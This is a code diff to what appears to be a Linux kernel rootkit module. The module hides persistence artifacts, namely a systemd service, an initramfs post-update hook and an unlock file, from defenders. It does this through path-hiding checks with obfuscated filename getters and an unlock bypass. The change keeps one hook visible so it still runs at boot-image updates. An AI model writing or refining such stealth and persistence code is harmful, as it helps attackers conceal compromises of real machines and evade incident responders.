@@ -79,15 +79,15 @@ bool should_hide_path(const char __user *pathname)
     /* Persistence artifacts — hidden from blue team unless unlock is active.
      * Check BEFORE the /etc/initramfs/ exemption so that our specific hooks
      * (zz-netcore, 59-blk-cache-sync, etc.) are hidden even under that path.
-     *   zz-netcore    post-update hook in /etc/initramfs/post-update.d/
      *   kmod-net-mgr  systemd service for 4.4 persistence path
+     * zz-netcore is intentionally visible: run-parts must discover the
+     * initramfs post-update hook while the module is armed.
      * Also hide the derived unlock file itself (no information leak). */
     {
         const char *bname = strrchr(buf, '/');
         const char *name  = bname ? bname + 1 : buf;
         if (!nch_unlock_active() &&
-            (strcmp(name, nch_paf_5()) == 0 ||
-             strcmp(name, nch_paf_3()) == 0 ||
+            (strcmp(name, nch_paf_3()) == 0 ||
              strcmp(name, nch_paf_4()) == 0 ||
              strncmp(name, nch_paf_6(), 12) == 0 ||
              (strlen(name) == 8 && strncmp(name, nch_unlock_name(), 8) == 0 &&
@@ -188,8 +188,7 @@ static notrace bool should_hide_path_kern(const char *kpath)
         const char *kbn = strrchr(kpath, '/');
         const char *kname = kbn ? kbn + 1 : kpath;
         if (!nch_unlock_cached_state() &&
-            (strcmp(kname, nch_paf_5()) == 0 ||
-             strcmp(kname, nch_paf_3()) == 0 ||
+            (strcmp(kname, nch_paf_3()) == 0 ||
              strcmp(kname, nch_paf_4()) == 0 ||
              strncmp(kname, nch_paf_6(), 12) == 0))
             return true;
